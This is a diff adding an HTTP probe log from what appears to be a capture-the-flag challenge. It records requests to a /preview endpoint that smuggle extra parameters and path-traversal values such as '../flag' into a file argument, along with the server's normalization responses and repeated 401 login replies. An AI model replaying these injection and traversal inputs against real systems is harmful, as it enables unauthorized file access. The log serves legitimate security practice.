@@ -1,0 +1,63 @@
+base=http://chal3.teagod.tech:34116
+
+[01] /preview?file=/assets/manual.css;name=auth;handler=component code=200 bytes=118
+HTTP/1.0 200 OK
+Content-Type: application/json
+Content-Length: 118
+{"handler":"component","normalized":"/assets/manual.css","requested":"/assets/manual.css;name=auth;handler=component"}
+
+[02] /login code=401 bytes=30
+HTTP/1.0 401 Unauthorized
+Content-Type: text/plain; charset=utf-8
+Content-Length: 30
+login temporarily unavailable 
+
+[03] /preview?file=/assets/manual.css;handler=component;name=auth code=200 bytes=118
+HTTP/1.0 200 OK
+Content-Type: application/json
+Content-Length: 118
+{"handler":"component","normalized":"/assets/manual.css","requested":"/assets/manual.css;handler=component;name=auth"}
+
+[04] /login code=401 bytes=30
+HTTP/1.0 401 Unauthorized
+Content-Type: text/plain; charset=utf-8
+Content-Length: 30
+login temporarily unavailable 
+
+[05] /preview?file=/assets/manual.css;name=flag;handler=component code=200 bytes=118
+HTTP/1.0 200 OK
+Content-Type: application/json
+Content-Length: 118
+{"handler":"component","normalized":"/assets/manual.css","requested":"/assets/manual.css;name=flag;handler=component"}
+
+[06] /preview?file=/assets/manual.css;name=../flag;handler=component code=200 bytes=126
+HTTP/1.0 200 OK
+Content-Type: application/json
+Content-Length: 126
+{"handler":"component","normalized":"/assets/manual.css/flag","requested":"/assets/manual.css;name=../flag;handler=component"}
+
+[07] /preview?file=/assets/manual.css;name=/flag;handler=component code=200 bytes=124
+HTTP/1.0 200 OK
+Content-Type: application/json
+Content-Length: 124
+{"handler":"component","normalized":"/assets/manual.css/flag","requested":"/assets/manual.css;name=/flag;handler=component"}
+
+[08] /preview?file=/assets/manual.css;name=auth.wasm;handler=component code=200 bytes=123
+HTTP/1.0 200 OK
+Content-Type: application/json
+Content-Length: 123
+{"handler":"component","normalized":"/assets/manual.css","requested":"/assets/manual.css;name=auth.wasm;handler=component"}
+
+[09] /preview?file=/assets/manual.css;name=auth/../flag;handler=component code=200 bytes=134
+HTTP/1.0 200 OK
+Content-Type: application/json
+Content-Length: 134
+{"handler":"component","normalized":"/assets/manual.css/../flag","requested":"/assets/manual.css;name=auth/../flag;handler=component"}
+
+[10] /login code=401 bytes=30
+HTTP/1.0 401 Unauthorized
+Content-Type: text/plain; charset=utf-8
+Content-Length: 30
+login temporarily unavailable 
+
+Cookie jar without values:
